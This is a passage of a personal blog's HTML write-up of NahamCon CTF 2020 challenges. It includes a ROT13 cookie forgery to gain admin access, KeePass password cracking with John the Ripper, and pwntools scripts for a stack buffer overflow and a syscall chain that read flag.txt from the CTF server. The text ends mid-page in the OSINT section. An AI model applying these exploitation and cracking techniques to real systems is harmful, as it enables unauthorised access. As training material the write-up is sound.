@@ -1,0 +1,782 @@
+<!DOCTYPE html>
+<html lang="en-US">
+  <head>
+
+    <!-- Favicon -->
+    <link rel="icon" href="/favicon.ico" type="image/x-icon" />
+    <!-- Global site tag (gtag.js) - Google Analytics -->
+    <script async src="https://www.googletagmanager.com/gtag/js?id=UA-125438475-1"></script>
+    <script>
+      window.dataLayer = window.dataLayer || [];
+      function gtag(){dataLayer.push(arguments);}
+      gtag('js', new Date());
+
+      gtag('config', 'UA-125438475-1');
+    </script>
+
+    <meta charset='utf-8'>
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <link rel="stylesheet" href="/assets/css/style.css?v=bcbe59b97443d4208e1bb616f78a25aac6de24cf">
+
+    
+      <meta property="og:image:secure_url" content="http://localhost:4000/images/CTF/NAHAMCONCTF2020/logo.png" />
+    
+
+<!-- Begin Jekyll SEO tag v2.5.0 -->
+<title>NahamCon CTF 2020 | RazviOverflow</title>
+<meta name="generator" content="Jekyll v3.7.3" />
+<meta property="og:title" content="NahamCon CTF 2020" />
+<meta name="author" content="Razvi" />
+<meta property="og:locale" content="en_US" />
+<meta name="description" content="NahamCon CTF 2020 challenge writeups." />
+<meta property="og:description" content="NahamCon CTF 2020 challenge writeups." />
+<link rel="canonical" href="http://localhost:4000/ctfwriteups/NAHAMCONCTF2020/" />
+<meta property="og:url" content="http://localhost:4000/ctfwriteups/NAHAMCONCTF2020/" />
+<meta property="og:site_name" content="RazviOverflow" />
+<meta property="og:image" content="http://localhost:4000/images/CTF/NAHAMCONCTF2020/logo.png" />
+<meta property="og:type" content="article" />
+<meta property="article:published_time" content="2020-06-14T00:00:00+02:00" />
+<script type="application/ld+json">
+{"description":"NahamCon CTF 2020 challenge writeups.","author":{"@type":"Person","name":"Razvi"},"@type":"BlogPosting","url":"http://localhost:4000/ctfwriteups/NAHAMCONCTF2020/","image":"http://localhost:4000/images/CTF/NAHAMCONCTF2020/logo.png","headline":"NahamCon CTF 2020","dateModified":"2020-06-14T00:00:00+02:00","datePublished":"2020-06-14T00:00:00+02:00","mainEntityOfPage":{"@type":"WebPage","@id":"http://localhost:4000/ctfwriteups/NAHAMCONCTF2020/"},"@context":"http://schema.org"}</script>
+<!-- End Jekyll SEO tag -->
+
+
+  </head>
+
+  <body>
+
+    <header style="padding-top: 10px; padding-bottom: 10px; margin-bottom: 10px;">
+      <div class="container">
+        <h1>RazviOverflow</h1>
+        <h2 style="color: #666;">Exploit code, not people.</h2>
+
+        <section id="downloads">
+          
+          <a href="/" class="btn btn-root-page"><span class="icon"></span>Root page</a>
+          <a href="https://twitter.com/razvieu?lang=en" class="btn btn-twitter"><span class="icon"></span>Twitter</a>
+          <a href="http://github.com/RazviOverflow/razvioverflow.github.io" class="btn btn-github"><span class="icon"></span>View on GitHub</a>
+        </section>
+      </div>
+    </header>
+
+    <div class="container">
+
+      
+
+      <section id="title" style="margin-bottom: 0px;">
+        <h1 style="font-size: 30px; margin-bottom: 0px;">NahamCon CTF 2020</h1>
+        
+          <date style="font-size: 13px; color: #666;">Posted on 14 Jun 2020. 
+              <!-- 
+              
+              
+                Last modified on .
+               -->
+          </date>
+        
+      </section>
+
+      
+      <section id="tags">
+          <span>
+                
+                  
+                  <a href="/tags/ctf"><nobr>ctf</nobr></a>
+                
+                  
+                  <a href="/tags/writeup"><nobr>writeup</nobr></a>
+                
+                  
+                  <a href="/tags/nahamcon"><nobr>nahamcon</nobr></a>
+                
+                  
+                  <a href="/tags/nahamconctf"><nobr>nahamconctf</nobr></a>
+                
+          </span>
+      </section>
+      
+      <section align="justify" id="main_content">
+        <p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/logo.png" width="600" />
+</p>
+
+<p>Main CTF page: <a href="https://ctf.nahamcon.com/">https://ctf.nahamcon.com/</a><br />
+CTFTime even page: <a href="https://ctftime.org/event/1067">https://ctftime.org/event/1067</a><br />
+Conference page: <a href="https://nahamcon.splashthat.com/">https://nahamcon.splashthat.com/</a></p>
+
+<p>NahamCon 2020 was a conference and a CTF organized by <a href="https://twitter.com/NahamSec">Naham Sec</a>, <a href="https://twitter.com/_johnhammond">John Hammond</a>, <a href="https://twitter.com/thecybermentor">The Cyber Mentor</a> and <a href="https://twitter.com/stokfredrik">STÖK</a>. The CTF was with no doubts one of the best I participated so far. I’d like to say thanks to all the admins, organizers and authors for this fantastic CTF. It was truly a great experience, the infrastructure was on point and the challenges as well. Top notch quality. The level was also very good, there were challenges for everybody ranging from beginner to advanced. Thank everybody involved in it for these ~30 hours, I enjoyed it and learned quite a few things, which is always the ultimate goal. Looking forward to the next instance :)</p>
+
+<p>This time I participated along with <a href="https://twitter.com/ManuSanchez54">Kashmir54</a>. We finished in 205th-203rd position. We’re happy not only with the result, but also with the concepts and techniques we’ve learned in this CTF. Each CTF feels like we’re actually progressing, and that’s fantastic. Our knowledge is still at beginners level but we are slowly and steady getting stronger :)</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/scoreboard.png" />
+  <img src="/images/CTF/NAHAMCONCTF2020/scoreboard0.png" />
+</p>
+
+<p>The CTF had several categories. In this page you will find the writeups for some of the challenges we solved:</p>
+<ul>
+  <li>Warmup:
+    <ul>
+      <li>Read the rules, CLIsay, Metameme, Mr.Robot, UGCC, Easy Keesy and Pang.</li>
+    </ul>
+  </li>
+  <li>Binary Exploitation:
+    <ul>
+      <li>Dangerous and SaaS.</li>
+    </ul>
+  </li>
+  <li>OSINT:
+    <ul>
+      <li>Time Keeper, Finsta, New Years Resolution and Tron.</li>
+    </ul>
+  </li>
+  <li>Forensics:
+    <ul>
+      <li>Microsooft and Volatile.</li>
+    </ul>
+  </li>
+</ul>
+
+<h1 id="warmup">Warmup</h1>
+<h2 id="read-the-rules">Read The Rules</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/readtherules0.png" />
+</p>
+
+<p>This challenge was very easy, hence the category <code class="highlighter-rouge">warmup</code>. The flag was hidden in the <a href="https://ctf.nahamcon.com/rules">rules webpage</a>’s source code.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/readtherules1.png" />
+</p>
+
+<p>Flag is: flag{we_hope_you_enjoy_the_game}</p>
+
+<h2 id="clisay">CLIsay</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/clisay0.png" />
+</p>
+
+<p>In this challenge we’re given a 64-bit ELF. Executing it requests for input. As always, the first thing to do with binaries is looking for hardcoded/static strings in them.</p>
+
+<p>This time turns out the flag was split in 2, but still hardcoded in the binary.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/clisay1.png" />
+</p>
+
+<p>Flag is: flag{Y0u_c4n_r3Ad_M1nd5}</p>
+
+<p>Notice how I used <code class="highlighter-rouge">rabin2 -zzz</code> to get the strings of the binary. It is an alternative to the all-mighty <code class="highlighter-rouge">strings</code>.</p>
+
+<h2 id="metameme">Metameme</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/metameme0.png" />
+</p>
+
+<p>This time the downloaded file is a JPG image.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/metameme1.png" />
+</p>
+
+<p>The image looks pretty normal at a first glance. As always, the next step it to inspect the metadata in case there is something useful. This time there was! The flag was the author’s name.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/metameme2.png" />
+</p>
+
+<p>The flag is: flag{N0t_7h3_4cTuaL_Cr3At0r}</p>
+
+<h2 id="mr-robot">Mr. Robot</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/mrrobot0.png" />
+</p>
+
+<p>In this challenge we must inspect a webpage and see where the flag is hidden.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/mrrobot1.png" />
+</p>
+
+<p>The frontpage has a mr.robot image that is some sort of rabbit hole. Nothing interesting can be found in it nor in the image.</p>
+
+<p>Since the title is “Mr. <strong>Robot</strong>”, it’s worth checking robots.txt.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/mrrobot2.png" />
+</p>
+
+<p>And indeed the flag was there :)
+The flag is: flag{welcome_to_robots.txt}</p>
+
+<h2 id="ugcc">UGCC</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/ugcc0.png" />
+</p>
+
+<p>This time we must go through a login panel.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/ugcc1.png" />
+</p>
+
+<p>The logic step here is to check the admin user. Looks like admin login has been disabled. Any other username doesn’t work either.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/ugcc2.png" />
+</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/ugcc3.png" />
+</p>
+
+<p>Inspecting the cookies of the site we spot that there is a cookie named <code class="highlighter-rouge">user</code> whose value, when trying to log in as abcd, is nopq. nopq is “abcd” ciphered with a caesar cipher with shift value 13, aka ROT13.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/ugcc4.png" />
+</p>
+
+<p>What we can do now is change the cookie’s value to nqzva, which is ROT13(admin).</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/ugcc5.png" />
+</p>
+
+<p>The flag is: flag{H4cK_aLL_7H3_C0okI3s}</p>
+
+<h2 id="easy-keesy">Easy Keesy</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/eeasykeesy0.png" />
+</p>
+
+<p>After downloading the file, we must use the <code class="highlighter-rouge">file</code> command in order to see what we’re dealing with.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/eeasykeesy1.png" />
+</p>
+
+<p>The file is a Keepass database. It is, obviously, password-protected.</p>
+
+<p>I’ll be using John the Ripper and, of course, rockyou :) https://bytesoverbombs.io/cracking-everything-with-john-the-ripper-d434f0f6dc1c</p>
+
+<p>The first thing to do is converting the actual database into a hash understandable by John the Ripper. To do so, use the tools provided by john. In this case, keepass2john:</p>
+
+<p><code class="highlighter-rouge">/usr/sbin/keepass2john easy_keesy &gt; keepass_hash</code></p>
+
+<p>After obtaining the hash, I launched John the Ripper with rockyou as wordlist.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/eeasykeesy2.png" />
+</p>
+
+<p>In order to open the database, you must install kpcli (keepas command line interface) <a href="http://kpcli.sourceforge.net/">http://kpcli.sourceforge.net/</a></p>
+
+<p>After installing kcpli, use the following command sequence:</p>
+
+<div class="highlighter-rouge"><div class="highlight"><pre class="highlight"><code>kpcli
+open eeasy_keesy (or the password db’s name)
+ls
+cd Root
+show -f 0 or show -f flag
+</code></pre></div></div>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/eeasykeesy3.png" />
+</p>
+
+<p>The flag is: flag{jtr_found_the_keys_to_kingdom}</p>
+
+<h2 id="pang">Pang</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/pang0.png" />
+</p>
+
+<p>The downloaded file has no extension. Once again, we use <code class="highlighter-rouge">file</code> to see its signature.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/pang1.png" />
+</p>
+
+<p>Its header corresponds to a PNG file. However, the file is corrupted.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/pang2.png" />
+</p>
+
+<p>Usually when the file is corrupted means it has some missplaced, corrupted or missing bytes. You can use tools like <code class="highlighter-rouge">xxd</code> or whatever hexeditor to inspect them.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/pang3.png" />
+</p>
+
+<p>Inspecting the file with <code class="highlighter-rouge">xxd</code> allows us to see the flag is actually embedded into it.</p>
+
+<p>The flag is: flag{wham_bam_thank_you_for_the_flag_maam}</p>
+
+<h1 id="binary-exploitation">Binary Exploitation</h1>
+<h2 id="dangerous">Dangerous</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/dangerous0.png" />
+</p>
+
+<p>In this case the downloaded file is an ELF-64 binary. At execution, the binary asks for input and simply returns it with some sort of sword.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/dangerous2.png" />
+</p>
+
+<p>Since we’re in the binary exploitation category, there is obviously reversing involved :)</p>
+
+<p>I will be using <a href="https://github.com/radareorg/cutter">cutter</a>, radare2’s GUI. However, you can use the debugger you’re most comfortable with.</p>
+
+<p>The first step, as always, when reversing a binary is to inspect its protections. We can see the binary has the NX bit activated. Additionally, <strong>it is stripped</strong>. That means, the binary contains no debugging info nor symbols info, making the reversing process a little bit harder but not impossible. More info about stripped binaries <a href="https://en.wikipedia.org/wiki/Stripped_binary">here</a>.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/dangerous1.png" />
+</p>
+
+<p>Since the binary is stripped, initially we have no idea where functions are.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/dangerous3.png" />
+</p>
+
+<p>However, we can take a look at the static strings and see from where (cross reference) is <em>What’s your name</em> called.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/dangerous4.png" />
+</p>
+
+<p>It’s called from 0x401290. Since there is no PIE invovled, we know the <code class="highlighter-rouge">.text</code> section addresses remain unchanged.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/dangerous5.png" />
+</p>
+
+<p>We can see the binary calls <code class="highlighter-rouge">read(stdin, buffer, 0x200)</code> in order to get user input. The buffer is located at <code class="highlighter-rouge">[rbp-0x210]</code> and read reads up to 0x200 bytes (that is from rbp-0x210 up to rbp-0x10). So, apparently, no buffer overflow is possible.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/dangerous6.png" />
+</p>
+
+<p>Further inspecting the code, right below main there’s the function we’re interested in. At address 0x401312 starts a function that reads a file called flag.txt and prints it. That’s our objective. Since, again, there is no PIE, the address 0x401321 is pretty important to us and we must, somehow, hijack the binary’s execution flow and set the instruction pointer (RIP) to execute that code.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/dangerous7.png" />
+</p>
+
+<p>Upon closer inspection, right after printing <em>“What’s your name</em>, there is a call to strlen that’s, apparently, of no use.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/dangerous8.png" />
+</p>
+
+<p>However, the result of strlen (stored in register RAX) is added to rdx, which is the bass address of the buffer the user input will be stored in. That is, strlen modifies the address where the read() function will start writing our input. In other words, instead of writing from rbp-0x210, it starts writing at some higher address (e.g rbp-0x160). If we’re lucky enough, we’ll be able to overwrite the stack and the saved return address of main.</p>
+
+<p>In order to see how much room do we have, we can debug the program and check the value of RAX after the addition.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/dangerous9.png" />
+</p>
+
+<p>After the addition, rax is 0x7ffc22934937 (this address will change everytime you execute the binary as long as ASLR is enabled, and it should always be). We can now get the difference with rbp so we can calculate the bytes we can read.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/dangerous10.png" />
+</p>
+
+<p>rbp is at 0x7ffc22934b20. Getting the offset is as simple as subtracting rbp - rax (0xb20 - 0x937) = 0x1e9. There is enough room space to overwrite the stack :).</p>
+
+<p>Remember we write up to 0x200 input size and now we know our input is being written from rbp -0x1e9. Our payload now is fairly simple: 0x1e9 padding to reach rbp. 0x8 more padding to reach saved rip (or return address) and then the address of the function that reads flag.txt: 0x401312.</p>
+
+<p>The script I used is the following one:</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># RazviOverflow</span>
+<span class="c"># Python3</span>
+<span class="kn">from</span> <span class="nn">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="c">#binary = process("./dangerous")</span>
+<span class="n">binary</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s">"jh2i.com"</span><span class="p">,</span> <span class="mi">50011</span><span class="p">)</span>
+
+<span class="n">payload</span> <span class="o">=</span> <span class="n">b</span><span class="s">"A"</span> <span class="o">*</span> <span class="mh">0x1f1</span> <span class="o">+</span> <span class="n">p64</span><span class="p">(</span><span class="mh">0x401312</span><span class="p">)</span>
+
+<span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">())</span>
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+<span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recvall</span><span class="p">())</span>
+</code></pre></div></div>
+<p>I tested it locally creating a custom flag.txt and it worked. Then I run it remotely and got the flag :)</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/dangerous11.png" />
+</p>
+
+<p>The flag is: flag{legend_of_zelda_overflow_of_time}</p>
+
+<h2 id="saas">SaaS</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/saas0.png" />
+</p>
+
+<p>Once again, another ELF-64 binary is downloaded. When we execute it asks about several register’s values.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/saas1.png" />
+</p>
+
+<p>Basically we can assume it allows us to define register’s values and then execute the corresponding syscall, defined by the <code class="highlighter-rouge">rax</code> register. However, assuming things is not the correct approach. So we reverse it :)</p>
+
+<p>Reversing the binary reveals it does indeed call syscall and gives the registers the values we tell it to do so.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/saas7.png" />
+</p>
+
+<p>However, there is a call to <code class="highlighter-rouge">blacklisted</code> that checks if the value we give to <code class="highlighter-rouge">rax</code> is one of the following:</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/saas8.png" />
+</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/saas2.png" />
+</p>
+
+<p>Os in this challenge we have to basically open a file (assuming there is a flag.txt in the server) using only syscalls. The idea is to:</p>
+
+<ol>
+  <li>Use mmap to allocate a buffer.</li>
+  <li>Use read from stdin to write into the buffer the file’s name.</li>
+  <li>Use open to open the file (referencing the buffer).</li>
+  <li>Use read to read from the file and store the result into the buffer.</li>
+  <li>Use write to write to the standard output the contents of the buffer.</li>
+</ol>
+
+<p>What I did is basically create a C code that performs all the actions and then reverse it in order to see what the syscalls look like.</p>
+
+<div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1">// RazviOverflow
+</span>
+<span class="cp">#include &lt;stdio.h&gt;
+#include &lt;sys/mman.h&gt;
+#include &lt;unistd.h&gt;
+#include &lt;sys/types.h&gt;
+#include &lt;sys/stat.h&gt;
+#include &lt;fcntl.h&gt;
+</span>
+<span class="kt">int</span> <span class="n">main</span><span class="p">(){</span>
+
+  <span class="kt">unsigned</span> <span class="kt">long</span> <span class="n">address</span><span class="p">;</span>
+  <span class="n">uint</span> <span class="n">fd</span><span class="p">;</span>
+
+  <span class="n">address</span> <span class="o">=</span> <span class="n">mmap</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span> <span class="mi">4096</span><span class="p">,</span> <span class="n">PROT_READ</span> <span class="o">|</span> <span class="n">PROT_WRITE</span><span class="p">,</span> <span class="n">MAP_ANONYMOUS</span> <span class="o">|</span> <span class="n">MAP_SHARED</span><span class="p">,</span> <span class="o">-</span><span class="mi">1</span><span class="p">,</span> <span class="mi">0</span><span class="p">);</span>
+
+  <span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span> <span class="n">address</span><span class="p">,</span> <span class="mi">8</span><span class="p">);</span> <span class="c1">// 0-&gt; stdin. 8 for flag.txt and ommit \n or whatever
+</span>
+  <span class="n">fd</span> <span class="o">=</span> <span class="n">open</span><span class="p">(</span><span class="n">address</span><span class="p">,</span> <span class="n">O_RDONLY</span><span class="p">);</span>
+
+  <span class="n">read</span><span class="p">(</span><span class="n">fd</span><span class="p">,</span> <span class="n">address</span><span class="p">,</span> <span class="mi">100</span><span class="p">);</span>
+
+  <span class="n">write</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span> <span class="n">address</span><span class="p">,</span> <span class="mi">100</span><span class="p">);</span> <span class="c1">// 1 -&gt; stdout
+</span>
+  <span class="k">return</span> <span class="mi">0</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div></div>
+
+<p>The entire syscall list can be found <a href="https://blog.rchapman.org/posts/Linux_System_Call_Table_for_x86_64/">here</a>.</p>
+
+<p>Compile the code, execute it and when the program asks for input simply wrtie the file’s name you want to read. As you can see, it works.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/saas4.png" />
+</p>
+
+<p>After you have a working compiled binary, reverse it in order to see what value the registers must have in order to mimic the behavior. <strong>Please keep in minds that insead of <code class="highlighter-rouge">ecx</code> you must use <code class="highlighter-rouge">r10</code></strong>. More info about <code class="highlighter-rouge">r10</code>/<code class="highlighter-rouge">ecx</code> <a href="https://unix.stackexchange.com/questions/421910/why-did-the-system-call-registers-and-order-change-from-intel-32bit-to-64bit#:~:text=The%20system%20call%20convention%20is,needs%20%25rcx%20for%20other%20purposes.">here</a></p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/saas5.png" />
+</p>
+
+<p>Once you copy all the values, you must provided them as input in the server. You have to write a script to automate the process since the binary is timed.</p>
+
+<p>Here’s the script I used: <em>it’s a bit messy</em></p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c"># RazviOverflow</span>
+<span class="c"># Python3</span>
+
+<span class="kn">from</span> <span class="nn">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span> <span class="nn">sys</span>
+
+<span class="c">#binary = process("saas")</span>
+<span class="n">binary</span> <span class="o">=</span> <span class="n">remote</span><span class="p">(</span><span class="s">"jh2i.com"</span><span class="p">,</span> <span class="mi">50016</span><span class="p">)</span>
+
+<span class="s">'''
+Enter rax (decimal): 0
+Enter rdi (decimal): 0
+Enter rsi (decimal): 0
+Enter rdx (decimal): 0
+Enter r10 (decimal): 0
+Enter r9 (decimal): 0
+Enter r8 (decimal): 0
+Rax: 0x0
+'''</span>
+
+<span class="c"># Syscalls:</span>
+<span class="c">#     rax, rdi, rsi, rdx, r10, r9, r8</span>
+<span class="n">mmap</span> <span class="o">=</span> <span class="p">[</span><span class="mi">9</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">4096</span><span class="p">,</span> <span class="mi">3</span><span class="p">,</span> <span class="mi">33</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">0</span><span class="p">]</span>
+
+<span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">())</span>
+<span class="n">message</span> <span class="o">=</span> <span class="s">""</span>
+<span class="k">for</span> <span class="n">value</span> <span class="ow">in</span> <span class="n">mmap</span><span class="p">:</span>
+  <span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="n">value</span><span class="p">))</span>
+  <span class="n">message</span> <span class="o">=</span> <span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">()</span>
+  <span class="k">print</span><span class="p">(</span><span class="n">message</span><span class="p">)</span>
+
+
+<span class="n">address</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">message</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="n">b</span><span class="s">"</span><span class="se">\n</span><span class="s">"</span><span class="p">)[</span><span class="mi">0</span><span class="p">]</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="n">b</span><span class="s">"0x"</span><span class="p">)[</span><span class="mi">1</span><span class="p">],</span> <span class="mi">16</span><span class="p">)</span>
+
+<span class="k">print</span><span class="p">(</span><span class="s">"Address of buffer is -&gt; "</span> <span class="o">+</span> <span class="nb">hex</span><span class="p">(</span><span class="n">address</span><span class="p">))</span>
+
+<span class="n">read</span> <span class="o">=</span> <span class="p">[</span><span class="mi">0</span><span class="p">,</span> <span class="n">address</span><span class="p">,</span> <span class="mi">8</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">0</span><span class="p">]</span>
+
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="mi">0</span><span class="p">))</span>
+<span class="k">for</span> <span class="n">value</span> <span class="ow">in</span> <span class="n">read</span><span class="p">:</span>
+  <span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">())</span>
+  <span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="n">value</span><span class="p">))</span>
+  
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="s">"flag.txt"</span><span class="p">)</span>
+<span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">())</span>
+
+<span class="n">open_function</span> <span class="o">=</span> <span class="p">[</span><span class="n">address</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">0</span><span class="p">]</span>
+
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="mi">2</span><span class="p">))</span>
+
+<span class="k">for</span> <span class="n">value</span> <span class="ow">in</span> <span class="n">open_function</span><span class="p">:</span>
+  <span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="n">value</span><span class="p">))</span>
+  <span class="n">message</span> <span class="o">=</span> <span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">()</span>
+  <span class="k">print</span><span class="p">(</span><span class="n">message</span><span class="p">)</span>
+<span class="n">message</span> <span class="o">=</span> <span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">()</span>
+<span class="n">file_descriptor</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">message</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="n">b</span><span class="s">"</span><span class="se">\n</span><span class="s">"</span><span class="p">)[</span><span class="mi">0</span><span class="p">]</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="n">b</span><span class="s">"0x"</span><span class="p">)[</span><span class="mi">1</span><span class="p">],</span> <span class="mi">16</span><span class="p">)</span>
+<span class="k">print</span><span class="p">(</span><span class="s">"File descriptor of flag.txt -&gt; "</span> <span class="o">+</span> <span class="nb">hex</span><span class="p">(</span><span class="n">file_descriptor</span><span class="p">))</span>
+
+<span class="n">read</span> <span class="o">=</span> <span class="p">[</span><span class="n">file_descriptor</span><span class="p">,</span> <span class="n">address</span><span class="p">,</span> <span class="mi">100</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">0</span><span class="p">]</span>
+
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="mi">0</span><span class="p">))</span>
+
+<span class="k">for</span> <span class="n">value</span> <span class="ow">in</span> <span class="n">read</span><span class="p">:</span>
+  <span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">())</span>
+  <span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="n">value</span><span class="p">))</span>
+  
+
+<span class="n">write</span> <span class="o">=</span> <span class="p">[</span><span class="mi">1</span><span class="p">,</span> <span class="n">address</span><span class="p">,</span> <span class="mi">100</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">0</span><span class="p">]</span>
+
+<span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="mi">1</span><span class="p">))</span>
+
+<span class="k">for</span> <span class="n">value</span> <span class="ow">in</span> <span class="n">write</span><span class="p">:</span>
+  <span class="k">print</span><span class="p">(</span><span class="n">binary</span><span class="o">.</span><span class="n">recv</span><span class="p">())</span>
+  <span class="n">binary</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="nb">str</span><span class="p">(</span><span class="n">value</span><span class="p">))</span>
+
+<span class="n">binary</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span>
+</code></pre></div></div>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/saas6.png" />
+</p>
+
+<p>The flag is: flag{rax_rdi_rsi_radical_dude}</p>
+
+<h1 id="osint">OSINT</h1>
+<h2 id="time-keeper">Time Keeper</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/timekeeper0.png" />
+</p>
+
+<p>https://apporima.com/</p>
+
+<p>The site we have to inspect is a blog-like page with several entries from the author. After spending some time looking at the website, I found nothing of interest. Then I uses <a href="https://web.archive.org">waybackmachine</a> to inspect the website.</p>
+
+<p>The blog has <a href="https://web.archive.org/web/*/https://apporima.com/">2 snapshots</a>, the first dating of April 2020. At that time, the first entry of the blog was talking about <em>forward slash flag dot txt</em> .</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/timekeeper1.png" />
+</p>
+
+<p>However, it doesn’t exist in the actual blog.</p>
+
+<p align="center">
